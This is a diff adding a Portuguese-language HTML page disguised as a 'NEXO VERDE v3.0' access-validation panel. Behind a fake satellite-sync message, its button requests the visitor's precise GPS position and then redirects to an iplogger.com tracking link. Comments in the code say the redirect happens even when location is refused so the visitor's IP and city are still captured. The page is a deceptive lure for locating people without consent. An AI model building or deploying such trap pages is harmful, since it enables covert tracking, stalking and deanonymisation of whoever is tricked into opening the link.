@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SISTEMA NEXO VERDE | AUTENTICAÇÃO</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', Courier, monospace; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .box { border: 2px solid #0f0; padding: 30px; text-align: center; width: 90%; max-width: 400px; box-shadow: 0 0 20px #0f0; border-radius: 5px; }
+        h2 { letter-spacing: 3px; margin-bottom: 10px; }
+        .btn { background: #0f0; color: #000; border: none; padding: 18px; width: 100%; font-weight: bold; cursor: pointer; margin-top: 25px; text-transform: uppercase; font-size: 16px; transition: 0.3s; }
+        .btn:hover { background: #fff; box-shadow: 0 0 15px #fff; }
+        #status { margin-top: 20px; font-size: 13px; color: #88ff88; border-top: 1px solid #0f03; padding-top: 15px; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h2>NEXO VERDE v3.0</h2>
+    <p>PAINEL DE BUSCA AVANÇADA</p>
+    <div id="status">> STATUS: AGUARDANDO VALIDAÇÃO DE TERMINAL...</div>
+    <button class="btn" onclick="obterGps()">VALIDAR ACESSO AGORA</button>
+</div>
+
+<script>
+    function obterGps() {
+        document.getElementById('status').innerHTML = "> SOLICITANDO ACESSO AO SATÉLITE...";
+        
+        // Tenta pegar o GPS exato antes de mandar pro IPLogger
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(sucesso, erro, {enableHighAccuracy: true});
+        } else {
+            // Se o navegador não suportar, vai direto
+            redirecionar();
+        }
+    }
+
+    function sucesso(pos) {
+        document.getElementById('status').innerHTML = "> LOCALIZAÇÃO OBTIDA. SINCRONIZANDO...";
+        setTimeout(redirecionar, 1000);
+    }
+
+    function erro() {
+        // Se a pessoa negar, ele vai pro IPLogger do mesmo jeito para tentar o IP (cidade)
+        redirecionar();
+    }
+
+    function redirecionar() {
+        window.location.href = "https://iplogger.com/Xe2MW";
+    }
+</script>
+
+</body>
+</html>
